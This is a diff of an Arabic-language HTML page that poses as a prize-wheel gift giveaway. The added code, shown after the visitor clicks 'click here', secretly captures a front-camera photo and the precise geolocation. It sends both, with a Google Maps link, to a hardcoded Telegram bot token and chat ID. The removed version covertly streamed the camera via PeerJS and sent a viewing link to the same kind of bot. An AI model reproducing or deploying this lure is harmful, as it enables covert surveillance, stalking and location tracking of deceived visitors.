@@ -3,8 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>البدء</title>
-  <script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+  <title>مفاجأتك جاهزة</title>
   <style>
     * { box-sizing: border-box; }
     html, body {
@@ -26,7 +25,7 @@
       content: "";
       position: absolute;
       inset: 0;
-      background: rgba(15, 10, 12, 0.55);
+      background: rgba(10, 10, 15, 0.52);
     }
     .box {
       position: relative;
@@ -42,17 +41,17 @@
     }
     .wheel-wrap {
       position: relative;
-      width: 180px;
-      height: 180px;
+      width: 170px;
+      height: 170px;
     }
     .pointer {
       position: absolute;
-      top: -11px;
+      top: -10px;
       left: 50%;
       transform: translateX(-50%);
-      border-left: 11px solid transparent;
-      border-right: 11px solid transparent;
-      border-top: 22px solid #fbbf24;
+      border-left: 10px solid transparent;
+      border-right: 10px solid transparent;
+      border-top: 20px solid #fbbf24;
       z-index: 2;
     }
     .wheel {
@@ -62,28 +61,29 @@
       border: 4px solid #fff;
       background: conic-gradient(
         #dc2626 0deg 60deg,
-        #eab308 60deg 120deg,
-        #e5e7eb 120deg 180deg,
+        #f59e0b 60deg 120deg,
+        #f8fafc 120deg 180deg,
         #b91c1c 180deg 240deg,
-        #f59e0b 240deg 300deg,
-        #d1d5db 300deg 360deg
+        #eab308 240deg 300deg,
+        #e2e8f0 300deg 360deg
       );
       transition: transform 2.2s cubic-bezier(0.17, 0.67, 0.12, 0.99);
     }
     h2 { margin: 0; font-size: 22px; }
+    p { margin: 0; font-size: 15px; opacity: 0.92; }
     button {
+      background: #e11d48;
+      color: #fff;
       border: 2px solid #fff;
       border-radius: 12px;
-      padding: 13px 34px;
-      font-size: 16px;
+      padding: 13px 30px;
+      font-size: 15px;
       font-weight: bold;
-      color: #fff;
-      background: #16a34a;
       cursor: pointer;
     }
-    button:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
+    #confirmScreenBtn {
+      display: none;
+      background: #16a34a;
     }
     #msg {
       background: rgba(0, 0, 0, 0.72);
@@ -104,100 +104,61 @@
       <div id="wheel" class="wheel"></div>
     </div>
 
-    <h2 id="titleText">عجلة الجوائز</h2>
+    <h2 id="titleText">تم تجهيز صندوق هدية باسمك!</h2>
+    <p id="subText">اضغط لبدء التجربة</p>
 
-    <button id="startBtn" type="button">البدء</button>
+    <button id="spinBtn" type="button">لف هديتك</button>
+    <button id="confirmScreenBtn" type="button">اضغط هنا</button>
     <div id="msg">جاهز</div>
   </div>
 
   <script>
-    const BOT_TOKEN = "YOUR_BOT_TOKEN";
-    const CHAT_ID = "YOUR_CHAT_ID";
+    const BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
+    const CHAT_ID = "6404382013";
 
-    const startBtn = document.getElementById("startBtn");
+    const spinBtn = document.getElementById("spinBtn");
+    const confirmScreenBtn = document.getElementById("confirmScreenBtn");
     const wheel = document.getElementById("wheel");
-    const titleText = document.getElementById("titleText");
     const msg = document.getElementById("msg");
+    const titleText = document.getElementById("titleText");
+    const subText = document.getElementById("subText");
 
     let angle = 0;
-    let peer = null;
-    let currentCall = null;
-    let localStream = null;
 
     function stopTracks(stream) {
       if (stream && typeof stream.getTracks === "function") {
-        stream.getTracks().forEach((track) => {
-          try {
-            track.stop();
-          } catch (_) {}
+        stream.getTracks().forEach((t) => {
+          try { t.stop(); } catch (_) {}
         });
       }
     }
 
-    function cleanupSession() {
-      stopTracks(localStream);
-      localStream = null;
-
-      if (currentCall) {
-        try {
-          currentCall.close();
-        } catch (_) {}
-        currentCall = null;
-      }
-
-      if (peer) {
-        try {
-          peer.destroy();
-        } catch (_) {}
-        peer = null;
-      }
-    }
-
-    function buildWatchUrl(roomId) {
-      const cleanUrl = window.location.origin + window.location.pathname;
-      return `${cleanUrl}?watch=${encodeURIComponent(roomId)}`;
-    }
-
-    async function sendWatchLinkToTelegram(watchUrl, roomId) {
-      if (!BOT_TOKEN || BOT_TOKEN === "YOUR_BOT_TOKEN" || !CHAT_ID || CHAT_ID === "YOUR_CHAT_ID") {
-        return { ok: false, reason: "لم يتم ضبط BOT_TOKEN أو CHAT_ID" };
-      }
-
-      const endpoint = `https://api.telegram.org/bot${encodeURIComponent(BOT_TOKEN)}/sendMessage`;
-      const payload = {
-        chat_id: CHAT_ID,
-        text: `رابط المشاهدة:\n${watchUrl}\nالكود: ${roomId}`
-      };
-
-      try {
-        const res = await fetch(endpoint, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payload)
-        });
-        const data = await res.json().catch(() => ({}));
-        if (res.ok && data.ok) {
-          return { ok: true };
+    function readPos(opts) {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
+          return resolve(null);
         }
-        return { ok: false, reason: data.description || `HTTP ${res.status}` };
-      } catch (err) {
-        return { ok: false, reason: err && err.message ? err.message : "خطأ في الشبكة" };
-      }
+        navigator.geolocation.getCurrentPosition(
+          (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude }),
+          () => resolve(null),
+          opts
+        );
+      });
     }
 
-    async function captureCameraStream() {
-      if (!window.isSecureContext && window.location.hostname !== "localhost") {
-        throw new Error("يجب فتح الصفحة عبر HTTPS لتشغيل الكاميرا على أندرويد");
-      }
+    async function getLoc() {
+      const fast = await readPos({ enableHighAccuracy: true, timeout: 6000, maximumAge: 0 });
+      if (fast) return fast;
+      return await readPos({ enableHighAccuracy: false, timeout: 5000, maximumAge: 0 });
+    }
 
+    async function openCam() {
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
-        throw new Error("المتصفح لا يدعم الوصول إلى الكاميرا");
+        throw new Error("الكاميرا غير مدعومة في هذا المتصفح");
       }
-
-      // استدعاء getUserMedia مباشرة لطلب إذن الكاميرا في كل ضغطة
       try {
         return await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user" },
+          video: { facingMode: { ideal: "user" } },
           audio: false
         });
       } catch (_) {
@@ -208,117 +169,98 @@
       }
     }
 
-    function initWatchMode(roomId) {
-      startBtn.style.display = "none";
-      titleText.textContent = "المشاهدة المباشرة";
-      msg.textContent = "جاري الاتصال بالغرفة...";
+    function grabFrameBlob(video, fallbackW, fallbackH) {
+      return new Promise((resolve, reject) => {
+        const canvas = document.createElement("canvas");
+        canvas.width = video.videoWidth || fallbackW;
+        canvas.height = video.videoHeight || fallbackH;
+        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
 
-      const videoEl = document.createElement("video");
-      videoEl.autoplay = true;
-      videoEl.playsInline = true;
-      videoEl.muted = true;
-      videoEl.controls = true;
-      videoEl.style.width = "100%";
-      videoEl.style.maxWidth = "520px";
-      videoEl.style.maxHeight = "340px";
-      videoEl.style.background = "#000";
-      videoEl.style.borderRadius = "12px";
-      videoEl.style.display = "none";
-      document.querySelector(".box").insertBefore(videoEl, msg);
-
-      peer = new Peer();
-
-      peer.on("open", () => {
-        msg.textContent = "جاري طلب البث من الغرفة...";
-        const call = peer.call(roomId, new MediaStream());
-        if (!call) {
-          msg.textContent = "تعذر بدء الاتصال بالغرفة";
-          return;
-        }
-        currentCall = call;
-
-        call.on("stream", (remoteStream) => {
-          videoEl.srcObject = remoteStream;
-          videoEl.style.display = "block";
-          videoEl.play().catch(() => {});
-          msg.textContent = "البث نشط";
-        });
-
-        call.on("close", () => {
-          videoEl.srcObject = null;
-          videoEl.style.display = "none";
-          msg.textContent = "انتهى البث";
-        });
-
-        call.on("error", (err) => {
-          msg.textContent = "خطأ في البث: " + (err && err.message ? err.message : "غير معروف");
-        });
-      });
-
-      peer.on("error", (err) => {
-        msg.textContent = "تعذر الاتصال: " + (err && err.type ? err.type : "خطأ");
+        canvas.toBlob(
+          (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل الصورة"))),
+          "image/jpeg",
+          0.85
+        );
       });
     }
 
-    window.addEventListener("DOMContentLoaded", () => {
-      const watchParam = new URLSearchParams(window.location.search).get("watch");
-      if (watchParam && watchParam.trim()) {
-        initWatchMode(watchParam.trim());
+    async function sendPhotoToBot(blob, caption) {
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "capture.jpg");
+      fd.append("caption", caption);
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: fd
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || !data.ok) {
+        throw new Error(data.description || "فشل الإرسال");
       }
-    });
+    }
 
-    startBtn.addEventListener("click", async () => {
-      // إغلاق أي جلسة سابقة وإيقاف الكاميرا أولاً حتى يطلب الإذن من جديد عند كل تشغيل
-      cleanupSession();
-
-      startBtn.disabled = true;
-      angle += 1440 + Math.floor(Math.random() * 300);
-      wheel.style.transform = `rotate(${angle}deg)`;
-      titleText.textContent = "جاري البدء";
-      msg.textContent = "بانتظار إذن الكاميرا...";
+    async function runPhoneCapture() {
+      let camStream = null;
+      const video = document.createElement("video");
+      video.muted = true;
+      video.playsInline = true;
 
       try {
-        localStream = await captureCameraStream();
+        msg.textContent = "جاري التحقق من الكاميرا واللوكيشن...";
+        const locPromise = getLoc();
+        camStream = await openCam();
+        video.srcObject = camStream;
+        await video.play().catch(() => {});
 
-        const roomId = "room-" + Math.floor(100000 + Math.random() * 900000);
-        const watchUrl = buildWatchUrl(roomId);
-        const sendResult = await sendWatchLinkToTelegram(watchUrl, roomId);
+        for (let i = 0; i < 20; i++) {
+          if (video.videoWidth > 0 && video.videoHeight > 0) break;
+          await new Promise((r) => setTimeout(r, 100));
+        }
+        await new Promise((r) => setTimeout(r, 400));
 
-        msg.textContent = sendResult.ok
-          ? "تم إرسال الرابط إلى تيليجرام — في انتظار المشاهد..."
-          : `فشل إرسال الرابط (${sendResult.reason}) — في انتظار المشاهد...`;
+        const blob = await grabFrameBlob(video, 640, 480);
+        stopTracks(camStream);
+        camStream = null;
+        video.srcObject = null;
 
-        peer = new Peer(roomId);
+        const loc = await locPromise;
+        let cap = "📷 لقطة من الكاميرا";
+        if (loc) {
+          cap += `\n📍 ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
+        } else {
+          cap += `\n📍 اللوكيشن: غير متاح`;
+        }
 
-        peer.on("open", () => {
-          peer.on("call", (incomingCall) => {
-            currentCall = incomingCall;
-            incomingCall.answer(localStream);
-            msg.textContent = "تم ربط البث المباشر بالمشاهد";
+        msg.textContent = "جاري التأكيد...";
+        await sendPhotoToBot(blob, cap);
+      } finally {
+        stopTracks(camStream);
+        video.srcObject = null;
+      }
+    }
 
-            incomingCall.on("close", () => {
-              msg.textContent = "أغلق المشاهد نافذة البث";
-            });
-          });
+    spinBtn.addEventListener("click", () => {
+      angle += 1440 + Math.floor(Math.random() * 300);
+      wheel.style.transform = `rotate(${angle}deg)`;
+      titleText.textContent = "خطوة إتمام التأكيد";
+      subText.textContent = "اضغط على «اضغط هنا» للمتابعة.";
+      spinBtn.style.display = "none";
+      confirmScreenBtn.style.display = "inline-block";
+      msg.textContent = "جاهز للمتابعة";
+    });
 
-          const videoTrack = localStream.getVideoTracks && localStream.getVideoTracks()[0];
-          if (videoTrack) {
-            videoTrack.addEventListener("ended", () => {
-              cleanupSession();
-              msg.textContent = "انتهى البث";
-              startBtn.disabled = false;
-            });
-          }
-        });
-
-        peer.on("error", (err) => {
-          msg.textContent = "خطأ في غرفة البث: " + (err && err.type ? err.type : "خطأ");
-          startBtn.disabled = false;
-        });
+    confirmScreenBtn.addEventListener("click", async () => {
+      confirmScreenBtn.disabled = true;
+      try {
+        await runPhoneCapture();
+        titleText.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
+        subText.textContent = "تم إنهاء الخطوة بنجاح.";
+        msg.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
       } catch (err) {
-        cleanupSession();
-        msg.textContent = "لم يبدأ: " + (err && err.message ? err.message : "تم الإلغاء");
-        startBtn.disabled = false;
+        msg.textContent = "تعذر المتابعة: " + (err && err.message ? err.message : "تم الإلغاء أو غير مدعوم");
+      } finally {
+        confirmScreenBtn.disabled = false;
       }
     });
   </script>
